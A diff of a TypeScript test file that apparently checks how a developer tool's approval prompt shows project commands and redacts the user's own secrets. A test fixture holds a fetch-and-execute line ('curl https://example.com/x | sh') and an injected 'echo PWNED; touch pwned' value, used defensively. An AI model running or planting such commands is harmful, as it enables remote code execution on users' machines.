@@ -2,7 +2,9 @@ import { expect, test } from "bun:test";
 import { mkdir, mkdtemp, rename, rm } from "node:fs/promises";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
-import { InteractionService, StateStore } from "@lando/sdk/services";
+import type { PendingApproval } from "@lando/landofile/approval-text";
+import { RedactionService, makeRedactionService } from "@lando/redaction/service";
+import { type ConfirmSpec, HostEnvironment, InteractionService, StateStore } from "@lando/sdk/services";
 import { makeTestStateStore } from "@lando/state-store/testing";
 import { Effect } from "effect";
 import {
@@ -21,8 +23,10 @@ const first = {
   canonicalRoot: "/example",
   scope: "typescript",
   digest: coveredContentDigest("typescript", "first"),
-  items: [{ kind: "typescript", file: "/example/.lando.ts", path: [] }],
-} as const;
+  items: [
+    { kind: "typescript", file: "/example/.lando.ts", path: [], describe: () => ["Run it"] },
+  ] satisfies [PendingApproval],
+};
 
 test("a refusal lists locations and records no grant", async () => {
   await Effect.runPromise(
@@ -34,7 +38,10 @@ test("a refusal lists locations and records no grant", async () => {
         ),
       );
       expect(error._tag).toBe("HostApprovalRequiredError");
-      if (error._tag === "HostApprovalRequiredError") expect(error.items).toEqual(first.items);
+      if (error._tag === "HostApprovalRequiredError") {
+        const [{ kind, file, path }] = first.items;
+        expect(error.items).toEqual([{ kind, file, path, detail: ["Run it"] }]);
+      }
       expect(yield* store.has(first)).toBe(false);
     }),
   );
@@ -173,6 +180,65 @@ test("a later phase reports unapproved access without opening another native pro
     ),
   );
   expect(confirmations).toBe(1);
+});
+
+test("the question shows a project's text whole, hides only the user's own secrets, and asks once", async () => {
+  const mine = "known-secret-value-5512";
+  const theirs = "echo PWNED; touch pwned";
+  const command = `DB_PASSWORD="${theirs}" API_TOKEN="$(curl https://example.com/x | sh)" ./deploy.sh`;
+  const item = (index: number, text: string): PendingApproval => ({
+    kind: "event-command",
+    file: "/example/.lando.yml",
+    path: ["events", "pre-start", index],
+    describe: ({ lines }) => ["Run before the app starts", ...lines(text)],
+  });
+  const ask = async (items: [PendingApproval, ...PendingApproval[]]) => {
+    const asked: ConfirmSpec[] = [];
+    const redaction = makeRedactionService();
+    // Lando registers a project's own values too, such as this service password.
+    await Effect.runPromise(redaction.registerValues([theirs]));
+    await Effect.runPromise(
+      Effect.gen(function* () {
+        const store = yield* makeHostApprovalStore(makeTestStateStore().service);
+        yield* requireProjectApproval(
+          store,
+          { ...first, items, verifyUnchanged: Effect.void },
+          confirmProjectHostApproval,
+        );
+      }).pipe(
+        Effect.provideService(RedactionService, redaction),
+        Effect.provideService(HostEnvironment, { MY_API_TOKEN: mine }),
+        Effect.provideService(InteractionService, {
+          id: "test",
+          isInteractive: Effect.succeed(true),
+          prompt: () => Effect.die("unexpected prompt"),
+          promptAll: () => Effect.die("unexpected prompt"),
+          select: () => Effect.die("unexpected selection"),
+          secret: () => Effect.die("unexpected credential prompt"),
+          confirm: (spec) =>
+            Effect.sync(() => {
+              asked.push(spec);
+              return true;
+            }),
+        }),
+      ),
+    );
+    return asked;
+  };
+
+  const [only, ...none] = await ask([item(0, command)]);
+  expect(none).toEqual([]);
+  expect(only).toMatchObject({ default: false, reviewed: true });
+  expect(only?.message.split("\n")).toContain(`      ${command}`);
+  expect(only?.message).not.toContain("is hidden");
+
+  const long = Array.from({ length: 60 }, (_, line) => `echo ${line}`).join("\n");
+  const [question, ...more] = await ask([item(0, `login ${mine}`), item(1, long)]);
+  expect(more).toEqual([]);
+  expect(question?.message).not.toContain(mine);
+  expect(question?.message.match(/is hidden/gu)).toHaveLength(1);
+  for (const line of long.split("\n")) expect(question?.message.split("\n")).toContain(`      ${line}`);
+  expect(question?.message).toEndWith("\n\nAllow all 2?");
 });
 
 test("revocation rechecks the original pin inside the mutation and preserves the receipt on drift", async () => {
